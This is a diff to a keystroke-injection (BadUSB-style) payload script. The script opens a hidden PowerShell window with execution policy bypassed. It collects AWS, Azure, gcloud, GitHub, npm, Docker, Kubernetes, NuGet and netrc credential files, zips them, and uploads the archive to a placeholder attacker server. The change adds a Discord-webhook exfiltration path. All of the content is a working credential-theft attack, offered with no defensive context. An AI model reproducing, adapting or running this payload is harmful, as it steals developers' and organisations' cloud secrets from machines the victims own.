@@ -2,12 +2,22 @@ DEFAULTDELAY 20
 DELAY 1800
 GUI r
 DELAY 700
-STRING powershell -w hidden -nop -ep bypass -c "$o=$env:TEMP+'\t';if(Test-Path $o){rm $o -Recurse
-STRING  -Force};mkdir $o|Out-Null;foreach($i in
+STRING powershell -w hidden -nop -ep bypass -c
+STRING  "$sg=@{s='#SINK#';w='#WEBHOOK#';u='http://#IP#:#PORT#/up'};function UD($f){if(!(Test-Path
+STRING  $f)){return};if($sg.s -eq
+STRING  'discord'){$b='----bd'+[guid]::NewGuid().ToString('N');$e=[Text.Encoding]::GetEncoding('iso-88
+STRING 59-1');$n=[IO.Path]::GetFileName($f);$y=[IO.File]::ReadAllBytes($f);$h="--$b`r`nContent-Disposi
+STRING tion:
+STRING  form-data; name=`"files[0]`"; filename=`"$n`"`r`nContent-Type:
+STRING  application/octet-stream`r`n`r`n";$t="`r`n--$b--`r`n";$w=New-Object
+STRING  Net.WebClient;$w.Headers.Add('Content-Type',"multipart/form-data;
+STRING  boundary=$b");try{$w.UploadData($sg.w,'POST',$e.GetBytes($h)+$y+$e.GetBytes($t))|Out-Null}catc
+STRING h{}}else{try{(New-Object
+STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$o=$env:TEMP+'\t';if(Test-Path
+STRING  $o){rm $o -Recurse -Force};mkdir $o|Out-Null;foreach($i in
 STRING  @("$env:USERPROFILE\.aws","$env:USERPROFILE\.azure","$env:APPDATA\gcloud","$env:APPDATA\gh","$
 STRING env:USERPROFILE\.npmrc","$env:USERPROFILE\.docker\config.json","$env:USERPROFILE\.kube","$env:A
 STRING PPDATA\NuGet\NuGet.Config","$env:USERPROFILE\.netrc")){if(Test-Path
 STRING  $i){Copy-Item $i ($o+'\'+(Split-Path $i -Leaf)) -Recurse -Force -EA 0}};Compress-Archive -Path
-STRING  ($o+'\*') -DestinationPath ($env:TEMP+'\t.zip') -Force;$w=New-Object
-STRING  Net.WebClient;$w.UploadFile('http://#IP#:#PORT#/up','POST',$env:TEMP+'\t.zip')|Out-Null"
+STRING  ($o+'\*') -DestinationPath ($env:TEMP+'\t.zip') -Force;UD $env:TEMP+'\t.zip'"
 ENTER
